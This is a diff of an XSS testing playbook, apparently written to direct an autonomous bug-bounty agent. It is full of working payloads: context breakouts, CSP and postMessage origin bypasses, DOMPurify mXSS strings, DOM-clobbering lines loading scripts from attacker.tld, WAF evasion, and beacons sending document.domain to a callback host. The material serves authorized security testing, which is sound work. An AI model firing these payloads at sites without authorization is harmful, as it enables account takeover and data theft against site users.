@@ -1,6 +1,6 @@
 ---
 name: xss
-description: Cross-Site Scripting (XSS) testing covering reflected, stored, DOM-based, CSP bypasses, prototype pollution, CSTI, and browser validation
+description: DOM XSS, sanitizer mXSS, postMessage trust boundaries, script gadgets and CSP bypass — the XSS that still pays on mature targets
 class: xss
 tier: core
 display_name: XSS (Cross-Site Scripting - Reflected, Stored, DOM)
@@ -19,198 +19,166 @@ keywords:
 - script injection
 closure: every reflection context and DOM sink shows contextual encoding or a named sanitizer on all attacker-reachable paths, or execution is proven
 ---
-# Cross-Site Scripting (XSS) Specialist Playbook
+# XSS (Cross-Site Scripting - Reflected, Stored, DOM)
 
-Cross-Site Scripting occurs when an application receives untrusted input and includes it in a web page or client-side execution context without proper validation or contextual escaping. On modern bug bounty platforms (HackerOne, Bugcrowd, YesWeHack), trivial reflected XSS on static pages is increasingly rare due to browser defenses and modern web frameworks. High-paying XSS bounties today focus on **DOM XSS in Single-Page Applications (React, Vue, Next.js), Client-Side Prototype Pollution (CSPP), insecure postMessage messaging, Client-Side Template Injection (CSTI), Mutation XSS (mXSS), and stored XSS in multi-tenant collaborative SaaS features**.
+## When this applies
 
-As an autonomous penetration testing agent, your objective is to prove uncontrolled client-side script execution or high-impact DOM manipulation with deterministic, observable evidence in a real browser session—while eliminating false positives from harmless reflections or CSP-blocked scripts.
+- A parameter reflects into HTML, an attribute, an inline script, or a JSON block, and `<`, `"`, `'`, or `` ` `` survives somewhere.
+- The bundle contains `innerHTML`, `insertAdjacentHTML`, `document.write`, `dangerouslySetInnerHTML`, `v-html`, `{@html}`, `bypassSecurityTrust*`, or a Markdown/rich-text renderer.
+- A sanitizer is present (`DOMPurify`, `sanitize-html`, `bleach`, `nh3`, `bluemonday`, `jsoup`) and attacker HTML is stored then rendered.
+- The page registers `message` listeners, embeds third-party frames, or is designed to be embedded (`frame-ancestors` set permissively).
+- A CSP header is worth reading: nonce/hash, `strict-dynamic`, `base-uri`, an allowlisted CDN, or a JSONP host.
+- User values reach email templates, PDF renderers, CSV/HTML exports, or admin support tooling (second-order rendering).
 
----
+## Mature-program reality
 
-## Core Rules for the Agent
+Reflected XSS into an auto-escaping template behind a nonce CSP is closed; do not re-prove it. What still breaks:
 
-0. **A `<script>` Inserted via `innerHTML` NEVER Executes — do not file it, and never use node count as an oracle.**
-   Measured in Chromium 159 on 2026-11-27: injecting `<script>window.__metis_xss=1</script>` through an `innerHTML` sink
-   produces `window.__metis_xss === undefined` **and** a script node present in the DOM. The node exists, a regex matches
-   it, and nothing ran. This is the single most common false negative in automated XSS checks, and it is why every row
-   in `payloads/xss_ladders` asserts the flag rather than the markup:
-   - WRONG oracle: `sink.querySelectorAll('script').length > 0`
-   - RIGHT oracle: `String(window.__metis_xss) === '1'` or `document.title === 'PWNED'`
-   The one exception is an element handler (`onerror`, `onload`, `onfocus`): those *do* fire through `innerHTML`, which
-   is why the ladders use `<img src=x onerror=…>` and not `<script>`.
+**Sanitizer reparse differentials, not 2020 MathML mXSS.** The class is: the sanitizer returns a *string*, and the app inserts it into a *different parser context* than the one the sanitizer reasoned about.
+- DOMPurify 3.4.4: `<select><button><selectedcontent></selectedcontent></button><option selected=javascript:1><img src=x onerror=...>` — the browser re-clones `<selectedcontent>` from the option *after* DOMPurify walked past that subtree, so the returned string carries an armed handler (CVE-2026-47423, fixed 3.4.5, Chromium/WebKit).
+- 3.4.x `IN_PLACE`: hooks that delete a node leave the detached subtree armed; clobbered roots keep attributes; cross-realm `instanceof` fails; shadow roots inside `<template>.content` escape the walk. Patched piecemeal through 3.4.17/3.5.0 — version-pinned only.
+- `SAFE_FOR_TEMPLATES` is a delimiter stripper, not a boundary: nested `<form>` and orphaned end tags let `{{...}}` reassemble on reparse (GHSA-qm7q-q8h9-jg8q).
+- SMIL `attributeName=href` guard is skipped under `PARSER_MEDIA_TYPE=application/xhtml+xml` (GHSA-c6gr-qvv4-5v3f).
 
-1. **Never Rely on Unverified `alert(1)` in Headless Mode**:
-   Headless Chromium (`agent_browser`) automatically dismisses modal dialogs (`alert`, `confirm`, `prompt`). A payload executing `alert(1)` will produce no visible state change and will fail validation. You MUST use DOM-observable side effects:
-   - `document.title = 'METIS_XSS_VERIFIED'`
-   - `window.__metis_xss = 1`
-   - `document.body.setAttribute('data-metis-xss', 'confirmed')`
-   - `console.log('METIS_XSS_DOM_CONFIRMED')` captured via browser console events.
-2. **Distinguish Harmless HTML Reflection from Executable Script Context**:
-   Reflecting `<tag>` characters is merely HTML injection unless the browser parser interprets and executes active JavaScript or event handlers (`onload`, `onerror`, `onfocus`, `ontoggle`). Always prove actual JavaScript execution in `agent_browser` or document the exact security barrier (such as strict CSP or sanitized innerText) blocking execution.
-3. **Capture Dual-Session Evidence for Stored XSS**:
-   For Stored XSS, proving execution requires two distinct sessions:
-   - **Session A (Attacker)**: Injects and persists the payload via Caido `repeat_request`.
-   - **Session B (Victim)**: Navigates to the rendered resource in `agent_browser` and observes DOM execution without having performed the injection.
-4. **Document CSP State Honestly**:
-   Always inspect the `Content-Security-Policy` header. If script execution is completely blocked by a strict nonce-based or hash-based CSP, do NOT report Critical/High XSS. Instead, evaluate CSP bypass vectors (JSONP endpoints, unsafe-inline fallback, base-uri injection) or report HTML Injection / Content Spoofing with appropriate severity.
-5. **Capture Caido HTTP Exchange IDs**:
-   Attach the Caido `request_id`s for the baseline and injection requests in `http_exchange_ids` when filing `create_vulnerability_report`.
+**DOM XSS lives in sinks the framework does not own.** React escapes JSX text but not `href`/`src` values, `window.open`, `router.push`, or a `postMessage` handler that assigns `innerHTML`. Analytics, chat widgets, A/B SDKs and support overlays are vanilla JS on the same origin.
 
----
+**postMessage has no framework help.** Origin checks written as `indexOf`, `startsWith`, `endsWith`, unanchored regex, or `new URL(o).host.endsWith(...)` are still shipping, and `event.source` is often treated as a substitute for origin when the frame is navigable.
 
-## 1. Modern Syntactic Contexts & Non-Destructive Probes
+**CSP gaps are usually omissions:** missing `base-uri` on a page that lazy-loads relative chunks; `script-src 'self'` on a host with JSONP or user uploads; `'strict-dynamic'` plus a DOM-XSS gadget; Trusted Types in report-only mode.
 
-Always determine the exact injection context before crafting payloads:
+**Stored XSS in the second render:** escaped in the UI, raw in the admin console, email, PDF invoice, Slack card, or webview.
 
-| Syntactic Context | Context Marker | Characters to Break Out | Minimal Non-Destructive Verification Payload |
-| :--- | :--- | :--- | :--- |
-| **HTML Body** | `<div>USER_INPUT</div>` | `< >` | `<svg onload=document.title='METIS_XSS_VERIFIED'>`<br>`<img src=x onerror=document.title='METIS_XSS_VERIFIED'>` |
-| **Quoted Attribute** | `<input value="USER_INPUT">` | `" ' >` | `" autofocus onfocus="document.title='METIS_XSS_VERIFIED'`<br>`" onmouseover="document.title='METIS_XSS_VERIFIED'` |
-| **URL / Href Attribute**| `<a href="USER_INPUT">` | None (if scheme parsed) | `javascript:document.title='METIS_XSS_VERIFIED'`<br>`javascript:void(document.title='METIS_XSS_VERIFIED')` |
-| **Inline Script String**| `<script>var a='USER_INPUT';</script>` | `' " \ </script>` | `';document.title='METIS_XSS_VERIFIED';//`<br>`</script><svg onload=document.title='METIS_XSS_VERIFIED'>` |
-| **Template Literal** | ``var a = `Hello ${USER_INPUT}`;`` | `${ } \` | `${document.title='METIS_XSS_VERIFIED'}` |
-| **JSON in Script Tag** | `<script type="application/json">` | `</script>` | `</script><svg onload=document.title='METIS_XSS_VERIFIED'>` |
-| **React / Next.js JSX** | `<a href={userInput}>` | None | `javascript:document.title='METIS_XSS_VERIFIED'` (in untrusted `href`/`src`) |
+## Fingerprint first
 
----
+1. `GET /` plus one authenticated page. Record verbatim `Content-Security-Policy` (and `-Report-Only`), `X-Frame-Options`, cookie names, framework markers (`__NEXT_DATA__`, `__NUXT__`, `ng-version`, `data-reactroot`, `v-app`). This one response picks the branch: nonce + `strict-dynamic` + `base-uri 'none'` → only a gadget or nonce reuse works; `'unsafe-inline'` or no CSP → one direct markup probe; `script-src 'self'` or an allowlisted host → hunt JSONP, uploads, or AngularJS there first.
+2. Reflect a canary in every parameter and in the fragment: `metis7x'"><svg/`. Read where it lands and which characters survive. `"` surviving in an attribute, or `<` in a text node, is the decision. Entity-encoded text node plus nonce CSP is a stop.
+3. `discover_api_surface` → `extract_endpoints_from_js` → `harvest_source_maps`, then grep the unminified tree for `innerHTML|insertAdjacentHTML|document.write|eval\(|new Function|location\s*=|postMessage|addEventListener\(['\"]message`. Maps turn "maybe DOM XSS" into a `file:line`.
 
-## 2. Modern Bug Bounty XSS Vectors
+## Test ladder
 
-### 1. DOM-Based XSS in Single-Page Applications (React, Next.js, Vue)
-Modern applications handle routing and state on the client side:
-- **Tainted Sources**: `location.search`, `location.hash`, `location.pathname`, `document.referrer`, `window.name`, `sessionStorage`, `localStorage`.
-- **Execution Sinks**: `element.innerHTML`, `element.outerHTML`, `document.write()`, `window.location.href`, `eval()`, `setTimeout(string)`, `dangerouslySetInnerHTML`, `v-html`.
-- **Client-Side Path Traversal (CSPT) to DOM XSS**:
-  When frontend code constructs dynamic API calls using URL segments:
-  ```javascript
-  const slug = location.pathname.split('/')[2];
-  fetch('/api/content/' + slug).then(r => r.json()).then(data => {
-      document.getElementById('view').innerHTML = data.html;
-  });
-  ```
-  Traversing the path (`/view/..%2f..%2fapi%2fuser%2fprofile`) can cause the fetch to load an attacker-controlled endpoint or open redirect that returns malicious HTML into the `innerHTML` sink.
+Each rung ends in a decision. A decisive negative means stop, not "try harder".
 
-### 2. Client-Side Prototype Pollution (CSPP) to DOM XSS
-When frontend JavaScript parses query parameters, hash fragments, or JSON objects recursively into global objects:
-1. **Probe Injection**:
-   - `?__proto__[src]=data:text/javascript,document.title='METIS_XSS_VERIFIED'`
-   - `?__proto__[url]=javascript:document.title='METIS_XSS_VERIFIED'`
-   - `?constructor[prototype][innerHTML]=<svg onload=document.title='METIS_XSS_VERIFIED'>`
-2. **Gadget Chains**:
-   - jQuery `< 3.4.0`: Object prototype pollution in `$.extend(true, {}, ...)` alters default options in `$.getScript` or HTML manipulation sinks.
-   - Lodash `< 4.17.12`: `template` options pollution.
-   - Script-loading gadgets: polluting `src`, `url`, or `nonce` properties on dynamic script tag builders.
+### Rung 1 — Context breakout, one probe per context
 
-### 3. Insecure `postMessage` Handlers & Origin Bypass Regex
-Modern SaaS platforms communicate across frames and integrations via `window.postMessage`:
-1. **Missing Origin Verification**:
-   - An event listener `window.addEventListener('message', (event) => { eval(event.data); })` that never checks `event.origin`.
-2. **Flawed Origin Regular Expressions**:
-   - Regex: `/https:\/\/app\.target\.com/` $\rightarrow$ Bypassed by `https://app.target.com.attacker.com` or `https://app.target.com:attacker.com`.
-   - String check: `event.origin.endsWith('target.com')` $\rightarrow$ Bypassed by `https://not-target.com`.
-   - Index check: `event.origin.indexOf('target.com') !== -1` $\rightarrow$ Bypassed by `https://target.com.attacker.com`.
-3. **Exploitation via Iframe Embed**:
-   In `agent_browser`, host or navigate to an iframe that sends crafted messages to the target window:
-   ```javascript
-   targetWindow.postMessage({ type: 'LOAD_CONTENT', payload: '<svg onload=document.title="METIS_XSS_VERIFIED">' }, '*');
-   ```
+**Probe** once per context. **Oracle:** `window.__metis_xss === '1'` after load, with a `securitypolicyviolation` listener asserting nothing was blocked. **Proves:** executable markup there.
 
-### 4. Client-Side Template Injection (CSTI)
-Occurs when frontend frameworks (Vue.js, Alpine.js, AngularJS) scan server-rendered HTML for template directives:
-- When server-side templates render user input into an HTML body that is subsequently mounted by Vue or Alpine:
-  - **Vue.js**: `{{_c.constructor('document.title="METIS_XSS_VERIFIED"')()}}`
-  - **AngularJS v1.x**: `{{constructor.constructor('document.title="METIS_XSS_VERIFIED"')()}}`
-  - **Alpine.js**: `<div x-data="{}" x-init="document.title='METIS_XSS_VERIFIED'">`
+| Context marker | Minimal probe |
+|---|---|
+| Text node `<div>HERE</div>` | `<img src=x onerror="window.__metis_xss='1'">` |
+| Quoted attribute `value="HERE"` | `"><img src=x onerror="window.__metis_xss='1'">` |
+| Unquoted attribute | `x onmouseover=window.__metis_xss=1 a=` |
+| `href`/`src` | `javascript:window.__metis_xss='1'` (click; React ≤18 warns but renders) |
+| Inline script string | `';window.__metis_xss='1';//` |
+| JSON in `<script type="application/json">` | `</script><img src=x onerror=...>` |
 
-### 5. Mutation XSS (mXSS), Sanitizer Footguns & Parser Differentials
-Modern sanitizers parse markup separately from the victim browser's live HTML5 tree builder. When browsers insert sanitized markup into the live DOM, parser quirks or namespace transitions re-mutate elements:
-- **MathML / SVG Namespace Switch**:
-  ```html
-  <math><mtext><table><mglyph><style><img src=x onerror=document.title='METIS_XSS_VERIFIED'></style>
-  ```
-- **Form Association / Foreign Object**:
-  ```html
-  <svg><foreignObject><div><style><a><style><img src=x onerror=document.title='METIS_XSS_VERIFIED'>
-  ```
-- **Sanitizer Config & Server-vs-Browser Differentials**: Check DOMPurify configurations (`ADD_TAGS`, `ADD_ATTR`, custom `uponSanitizeElement` / `afterSanitizeAttributes` hooks, `WHOLE_DOCUMENT`), and server-side sanitizers (`bleach`, `nh3`, `bluemonday`, `Jsoup`, `sanitize-html`/`jsdom`) whose DOM serializer produces trees re-parsed differently by live Chromium Blink.
+Use element handlers, never `<script>`: one created by `innerHTML` is inert by spec. If the probe reflects but does not run, ask *why* (encoding vs CSP vs sanitizer) — that answer routes you, and it is not a finding.
 
-### 6. Rich-Text Editors, Markdown ASTs & Diagram Renderers
-Applications built on React/Vue often avoid raw HTML inputs yet remain vulnerable inside rich-text and diagram pipelines:
-- **ProseMirror / TipTap JSON Schema Type Confusion**: If backend APIs persist raw editor JSON ASTs without strict schema validation, inspect `DOMSerializer` specs for array/object values inside attribute slots or URI scheme validation bypasses in link marks.
-- **Lexical / Slate / Quill Paste Transformers**: Inspect clipboard `paste` handlers (`$generateNodesFromDOM`) when importing external HTML markup before node sanitization.
-- **Mermaid & KaTeX**: Test flowchart node `htmlLabels` inside Mermaid blocks when `securityLevel` is not `'strict'`, and check whether raw KaTeX/Markdown outputs pass into `dangerouslySetInnerHTML`.
+### Rung 2 — CSP branch (one header, four decisions)
 
-### 7. DOM Clobbering & Bundler Runtime Gadgets (Webpack / Vite / Rollup)
-When HTML sanitization or CSP blocks inline scripts cleanly, check whether scriptless tags with `id` or `name` attributes can clobber global properties or bundler runtime lookups:
-- **Vite / Rollup / Webpack `currentScript` Shadowing**: Tags such as `<img name="currentScript" src="https://attacker.tld/evil.js">` shadow `document.currentScript` when `currentScript` is read dynamically to resolve lazy chunk base URLs (`CVE-2024-45812` / `CVE-2024-43788`).
-- **Global Config Shadowing**: `<a id=config><a id=config name=apiUrl href="https://attacker.tld/">` shadows `window.config.apiUrl` prior to dynamic `script` or `fetch` resolution.
+**Probe** one hypothesis. **Oracle:** the script runs with the policy still in force.
+- **Static nonce.** Fetch twice, diff `nonce="..."`. Identical → inject `<script nonce="STATIC">`. This is a full bypass and beats any gadget hunt.
+- **`base-uri` absent + relative chunks.** Inject `<base href="https://attacker.tld/">` before the app lazy-loads `./assets/chunk.js`. Oracle: your server logs the chunk path. Script execution even under `strict-dynamic`.
+- **Allowlisted host with a JSONP/expression sink.** CDN, `ajax.googleapis.com`, or `'self'` with `/api/*jsonp*`. Probe `<script src="/api/jsonp?callback=window.__metis_xss%3D1//">`. AngularJS from an allowlisted host: `<div ng-app ng-csp>{{$eval.constructor('window.__metis_xss=1')()}}</div>` needs no inline script.
+- **`strict-dynamic` + gadget.** `jQuery.html/parseHTML/getScript/globalEval`, Bootstrap `data-*`, `requirejs`, analytics queues, any `eval`-shaped helper reachable from a `data-` attribute or clobber. No gadget → the policy is closed for this class; say so.
 
-### 8. Modern CSP & Trusted Types Bypasses (`importmap`, `<base>`, Cloud Storage)
-- **Missing `base-uri` + `<base href>`**: When `script-src` relies on `'strict-dynamic'` or nonces without `base-uri`, injecting `<base href="https://attacker.tld/">` redirects relative `<script src="/assets/...">` or ES module imports.
-- **`<script type="importmap">`**: If HTML injection occurs before ES module execution on pages with `'self'`/`unsafe-inline` gaps, an injected import map remaps bare module specifiers (`import "lodash"`) to attacker-hosted modules.
-- **Cloud Storage Presigned URL Overrides**: On S3/GCS presigned file download links containing uploaded SVGs/HTML/XML, test appending `?response-content-type=text/html&response-content-disposition=inline`.
+### Rung 3 — DOM source to sink through the fragment
 
----
+**Probe:** `https://target/app#<img src=x onerror="fetch('//cb/'+document.domain)">`. **Oracle:** callback hit (or the flag when same-origin). **Proves:** a client source reaches an executing sink.
 
-## 3. Autonomous Metis Tool Orchestration for XSS
+The fragment is the best source: it never reaches the server, so no WAF, no log, no sanitizer, no CSRF token. Ranked sinks:
+1. `element.innerHTML = value`, `insertAdjacentHTML` — handlers fire.
+2. `$.html()`, `$.parseHTML(v,null,true)`, `v-html`, `{@html}`, `dangerouslySetInnerHTML`.
+3. `document.write(value)` — only during parse; after load it replaces the document and your oracle.
+4. `location = value`, `location.assign`, `window.open(v)`, `iframe.src = v` — `javascript:` runs in the current or child context.
+5. `eval`, `new Function`, `setTimeout(str)`, `new Worker(URL.createObjectURL(blob))`.
+6. `Range.createContextualFragment(v)` — common in sanitizer-adjacent code, often missed.
 
-### Step 1: Pre-Navigation CDP Tracing & Source Map Disk Extraction
-Never rely solely on post-load `agent-browser eval` hooks — boot-time DOM sinks, `fetch()` calls, and `addEventListener("message")` registrations finish executing before post-load `eval` runs!
-1. Run **pre-navigation CDP tracing** via `exec_command`:
-   ```bash
-   metis-dom-tracer "https://target.com/app?q=metis7x" --canary metis7x --header "Cookie: session=..."
-   ```
-   - Injects instrumentation via `Page.addScriptToEvaluateOnNewDocument` *before* the first script line runs.
-   - Enumerates `window` message listeners via CDP `DOMDebugger.getEventListeners`.
-   - Uses an ES6 `Proxy` on `MessageEvent.prototype.data` to discover expected JSON keys (`data.action`, `data.payload.html`) inside minified listeners.
-   - Parses the active `Content-Security-Policy` header for weaknesses (`missing_base_uri`, `strict_dynamic_gadget_surface`, `unsafe_eval_present`).
-2. Call `discover_api_surface(max_js_files=50, probe_source_maps=True)` and `harvest_source_maps(script_url=...)`:
-   - Extracts framework sinks (`dangerouslySetInnerHTML`, `v-html`, `bypassSecurityTrust*`), CSPT fetch interpolations (`cspt_fetch_interpolation`), and `postmessage_handlers`.
-   - Automatically unpacks first-party source maps to `/workspace/.metis/sourcemaps/<host>/` so you can run `rg` and `ast-grep` (`sg`) directly over the unminified TypeScript/React source tree!
+Not covered by auto-escaping: `href={apiData.url}`, `router.push(query.redirect)`, `<iframe src={userUrl}>`, and any message handler assigning `data.html`.
 
-### Step 2: Context-Aware Parameter & Blind XSS Probing
-1. Use `repeat_request` or custom Python scripts in `/workspace`: `compute_response_diff` automatically classifies syntactic reflection contexts (`reflection_contexts`: `script_json_or_config_block`, `inline_script_string`, `url_attribute`, `html_text_node`) and reports `surviving_special_chars`.
-2. For **Blind XSS** (admin/support portals, headers, webhook names): call `configure_callback_endpoint(injection_point="POST /api/tickets -> body.subject", request_id=...)` and plant inline telemetry (`blind_xss_telemetry.telemetry_fetch_expression`) so callbacks capture `location.origin`, `location.href`, and `document.title` as proof of JS execution.
+**CSPT into DOM XSS:** if the app fetches from a route segment (`fetch('/api/cards/'+id)`), try `id = ../../api/export?format=html` so the response is attacker-influenced HTML rendered by the same sink. Record `cspt_sink`; it chains even when the sink alone is dead.
 
-### Step 3: WAF Evasion & Payload Mutation
-If a WAF returns `blocked_by_waf: true` or a `403 Forbidden` response:
-1. Craft context-specific evasion variants in your custom scripts (HTML entities, event handlers `onloadstart`, string decoding `String.fromCharCode`).
-2. Replay variants using:
-   - **Alternative Delimiters**: `<svg/onload=...>`, `<svg	onload=...>`
-   - **Entity / Unicode Encoding in Attributes**: `" onfocus="&#x64;&#x6f;&#x63;&#x75;&#x6d;&#x65;&#x6e;&#x74;...`
-   - **Parentheses-Free Execution**: `<svg onload="window['document']['title']='METIS_XSS_VERIFIED'">`
-   - **Zonal Transmutation**: Use `repeat_request(request_id, modifications={"transmute_zone": "multipart"})` to bypass JSON body WAF inspection rules.
+### Rung 4 — Sanitizer version, then reparse
 
-### Step 4: Browser Execution & Validator Verification
-Never conclude XSS solely from viewing reflection in raw HTTP responses:
-1. Open the injected URL or perform the trigger action in `agent_browser` (`--session <agent_name>`) and confirm observable DOM side effects (`document.title === 'METIS_XSS_VERIFIED'` or `window.__metis_xss`).
-2. **Validator (`role="validation"`) Note**: When independently reproducing a pure DOM or `postMessage` XSS in `agent-browser`, include a fresh cache-busting parameter (e.g. `&_verify=1`) so Caido captures a distinct `http_exchange_id` not matching the finder's exchange IDs, or record explicit `source_trace_confirmed=True` with your full reproduction trace summary.
+**Probe:** read the exact version from the bundle (`DOMPurify.version`, `dompurify@3.4.4`, source-map `package.json`) and find the insertion context. **Oracle:** the sanitized string, inserted the way the app inserts it, fires a handler. **Proves:** bypass.
 
----
+Do not spray mXSS lists; reason from the pair.
+- **Version.** <3.2.4 → template-literal regex mXSS (CVE-2025-26791). 3.4.4 → `<selectedcontent>` re-clone. 3.4.x <3.4.17 → `IN_PLACE`/shadow/SMIL variants. ≥3.5.1 → assume patched; look at config instead.
+- **Config.** `ADD_TAGS:['iframe','style']`, `ADD_ATTR:['target']`, `ALLOW_UNKNOWN_PROTOCOLS`, `WHOLE_DOCUMENT`, `RETURN_DOM`, `IN_PLACE`, or a hook that removes nodes. Each widens the tree the sanitizer promises about; a deleting hook leaves children armed in `IN_PLACE`.
+- **Context.** Sanitized as a body fragment, inserted into `<table>`, `<select>`, `<svg>`, `<template>`, or a shadow root. Build the payload inert in the sanitizer's namespace and active in the insertion namespace.
+- **Second parser.** `sanitize-html`+`jsdom`, `bleach`, `nh3`, `jsoup` serialize with a different tree builder than Blink. Duplicate attributes, `<form>` nesting, `</p>` recovery, and `attributeName` change meaning on reparse.
 
-## 4. Exploitation & High-Impact Chaining
+### Rung 5 — postMessage trust boundary
 
-On bug bounty platforms, an XSS report that merely changes `document.title` is often triaged as Medium. To achieve High or Critical bounty awards, demonstrate how the XSS primitive chains into core business impact:
+**Probe:** enumerate listeners before app JS runs (CDP `Page.addScriptToEvaluateOnNewDocument` hooking `addEventListener`, then `DOMDebugger.getEventListeners(window)`), read the handler from the map, send `{type:'__metis_probe',payload:'metis7x'}`. **Oracle:** a state change, a callback, or an error naming the schema. **Proves:** reachability; weaponise only after.
 
-1. **XSS to Account Takeover (Session Hijacking & Token Theft)**:
-   - If session tokens or JWTs are stored in `localStorage`, `sessionStorage`, or non-`HttpOnly` cookies, show that the script can access them.
-2. **XSS to One-Click CSRF / State Mutation**:
-   - Because XSS executes within the victim's authenticated origin, it can read anti-CSRF tokens directly from the DOM or meta tags and execute state-changing API calls (e.g. `fetch('/api/v1/user/email', { method: 'POST', body: JSON.stringify({ email: 'attacker@metis.local' }) })`).
-3. **CSPT + XSS Chaining**:
-   - Use `synthesize_attack_chains()` to link a `cspt_sink` with an unauthenticated JSON endpoint to turn a harmless API reflection into persistent DOM XSS.
+Bypass shapes by frequency:
+- `origin.indexOf('target.com') !== -1`, `startsWith('https://target.com')`, or unanchored `/^https:\/\/app\.target\.com/` → `https://app.target.com.attacker.tld`.
+- `endsWith('target.com')` or `new URL(o).host.endsWith('target.com')` → `https://eviltarget.com` (its `.host` ends with `target.com`).
+- No origin check but `event.source === iframe.contentWindow`: navigate your frame to your origin after load. Source identity survives; origin does not.
+- Relay into a `MessageChannel` port: the port has no origin, so one confused deputy defeats every later check.
+- Sender side: `parent.postMessage(token,'*')` on a frameable page. Frame it, listen, read the token — data theft with no XSS.
 
----
+Cross-origin postMessage XSS cannot read your flag from the attacker page. Beacon out (`new Image().src='//cb/'+document.domain`) and confirm with `check_callback_hits`.
 
-## 5. Verification Checklist Before Reporting
+### Rung 6 — DOM clobbering and scriptless takeover
 
-Before calling `create_vulnerability_report`, ensure your proof meets the highest evidentiary standard for bug bounty platforms:
+**Probe:** inject `<a id="metisclobber" href="//x">`, evaluate `typeof window.metisclobber` on the target origin. **Oracle:** `"object"` where the app expects a string. **Proves:** named-access clobbering is live.
 
-- [ ] **DOM Execution Verified**: Script execution must be observed in `agent_browser` (`document.title='METIS_XSS_VERIFIED'` or console log), not merely string reflection.
-- [ ] **Exact Context & Sink Specified**: Document the exact sink (`element.innerHTML`, `postMessage`, `dangerouslySetInnerHTML`, `location.href`).
-- [ ] **CSP Status Evaluated**:
-  - Document the presence or absence of `Content-Security-Policy`.
-  - If CSP is present, prove that the payload successfully executed or bypassed it (e.g. via existing script gadget, JSONP, or unsafe-inline).
-- [ ] **Dual-Principal Evidence (for Stored XSS)**: Provide the injection request from Attacker and the rendering request/DOM snapshot from Victim.
-- [ ] **HTTP Exchange IDs**: Attach Caido exchange IDs (`http_exchange_ids=[...]`).
-- [ ] **CWE Tagging**:
-  - Cross-Site Scripting (XSS): Set `cwe="CWE-79"`.
+Then target the reader:
+- `<a id=cfg><a id=cfg name=apiBase href="https://attacker.tld/">` → `window.cfg.apiBase` is attacker-controlled; `<form id=config><input name=url value="//attacker.tld"></form>` gives `config.url`.
+- `<img name="currentScript" src="https://attacker.tld/evil.js">` shadows `document.currentScript` for bundlers deriving a chunk base from it (Vite/webpack loader gadget class). Needs injection before the loader runs — SSR HTML early in the document.
+- `<base href>` is the sibling primitive: it rewrites every relative URL, module imports included.
+
+### Rung 7 — Stored and second-order
+
+**Probe:** store in the lowest-privilege field a different principal or renderer reads — display name, org name, ticket subject, webhook label, file name, CSV cell, calendar title, email variable. **Oracle:** execution in a *second principal's* session or a *second renderer*. **Proves:** stored XSS.
+
+Use `replay_across_principals` with two registered principals. The valuable second renderers have no CSP: email HTML, PDF generation (also check SSRF/LFI in the renderer), notification cards, Slack/Teams webhooks, mobile webviews, HTML exports opened from disk.
+
+### Rung 8 — Blind
+
+**Probe:** `configure_callback_endpoint`, then three transports because CSP may block any one: `new Image().src='//cb/t?d='+document.domain`, `navigator.sendBeacon('//cb/b',document.domain)`, `fetch('//cb/f?d='+document.domain,{mode:'no-cors'})`. **Oracle:** a hit carrying a value only the rendered page knows. **Proves:** execution where you cannot see the DOM.
+
+**Stop rules:** encoded reflection + per-response nonce and no static nonce → stop. Current sanitizer, default config, no reparse context → stop. Exact-string origin check *and* schema validation before any sink → stop. No sink in the map for the tainted source → stop.
+
+## Verification discipline
+
+- **One variable.** Baseline is the same request with `metis7x`; probe is the payload. A response byte-diff is not execution; the flag is.
+- **Control the handler.** Send `<img src=x>` with no handler through the same path. If the flag appears, your harness set it.
+- **Assert clean state.** Load the page, assert `window.__metis_xss === undefined`, then inject — otherwise you report your own instrumentation.
+- **CSP honesty.** A `securitypolicyviolation` with `violatedDirective: script-src`, `blockedURI: inline` means blocked. File HTML injection at that severity, not "CSP bypass". Report-only policies change nothing; never downgrade for them.
+- **Cross-origin proof needs a target-derived value** (`document.domain` plus a per-test token you placed in the fragment). A bare hit can be a referer or prefetch.
+- **Stored needs two principals**, and the render must not be the injector's own session.
+- **Version claims need the version.** For mXSS quote `DOMPurify.version`, the input string, the returned string, and the post-insert DOM.
+
+## Evidence to file
+
+- `http_exchange_ids` for baseline and probe (`repeat_request`; quote headers with `view_request`).
+- Verbatim CSP header and the branch taken (static nonce / base-uri / JSONP / gadget).
+- Sink as `file:line` from the unpacked map, plus the surrounding assignment.
+- DOM before/after: injected node and `window.__metis_xss`.
+- mXSS: version, input, returned string, post-insert DOM — the returned string alone proves nothing.
+- postMessage: listener source, origin-check line, message sent, callback JSON.
+- Stored: injection as principal A, render as principal B, `list_principals` output.
+- The validator re-runs the probe URL, the flag assertion, and the control. If it cannot reproduce from the exchange IDs alone, the report is not ready.
+
+## Dead ends
+
+- `<script>` through `innerHTML`/`insertAdjacentHTML` never executes; node-count and regex oracles false-positive everywhere.
+- `alert(1)` in headless: dialogs are auto-dismissed, nothing observable happens.
+- 2020 MathML/SVG mXSS (`<math><mtext><table><mglyph><style>...`) against DOMPurify ≥3.0: fixed.
+- `javascript:` in `<img src>`, cross-origin `<iframe src>`, or `<object data>`: no execution.
+- `document.write` after load: replaces the document; any "execution" is your own page.
+- `srcdoc` without `allow-scripts`; sandboxed frame without `allow-same-origin`: no script, no origin access.
+- Reflected XSS behind a per-response nonce + `strict-dynamic` with no gadget and no `base-uri` gap: closed.
+- `X-XSS-Protection`, UTF-7, `%00` truncation, `target="_blank"` tabnabbing: removed or inert.
+- `window.name` as a cross-origin channel: cleared/partitioned in current Chrome and Safari.
+
+## Chain opportunities
+
+Record with `record_primitive`, price with `synthesize_attack_chains`:
+- `xss_sink` (`file:line`) → token theft, one-click email change → reset → ATO, admin action as the victim, service-worker persistence.
+- `html_injection` with CSP holding → dangling-markup/form hijack of CSRF tokens or CSS exfiltration; chains with any CSP gap.
+- `csp_gap` (missing `base-uri`, JSONP on an allowlisted host, static nonce) → converts HTML injection into script execution. Highest-leverage primitive here.
+- `postmessage_sink` → token exfiltration from an embedded widget, or an action in the victim's authenticated frame.
+- `dom_clobber` → config/URL hijack → open redirect → OAuth code interception; `cspt_sink` → authenticated JSON read into a sink, or a state-changing GET SameSite would block.
